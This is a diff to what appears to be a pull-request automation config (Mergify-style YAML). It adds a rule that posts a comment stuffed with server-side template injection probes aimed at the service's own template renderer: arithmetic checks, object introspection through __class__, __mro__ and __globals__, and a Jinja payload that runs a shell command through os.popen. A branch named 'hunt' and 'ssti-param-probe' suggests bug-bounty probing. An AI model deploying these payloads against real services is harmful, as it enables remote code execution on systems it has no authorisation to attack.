@@ -18,3 +18,20 @@ pull_request_rules:
       label:
         add:
           - hunt
+  - name: ssti-param-comment
+    conditions:
+      - base=main
+      - head=ssti-param-probe
+    actions:
+      comment:
+        message: |
+          SSTI-PROBE-1
+          arith={{7*7}} sp={{ 7*7 }} pow={{7**7}} mul={{7*'7'}}
+          author={{ author }} title={{ title }} number={{ number }} base={{ base }} head={{ head }}
+          unknown={{ config }} {{ self }} {{ typo }}
+          attr={{ author.__class__ }} {{ author.__class__.__mro__ }}
+          jinja_rce={{ lipsum.__globals__['os'].popen('id').read() }}
+          jinja_cycler={{ cycler.__init__.__globals__ }}
+          jinja_stmt={% for x in range(2) %}x{% endfor %}
+          jinja_filter={{ author|upper }} {{ author|length }} {{ ''.__class__ }}
+          fmt=%s %(x)s ${7*7} <%= 7*7 %> {{7*7}}
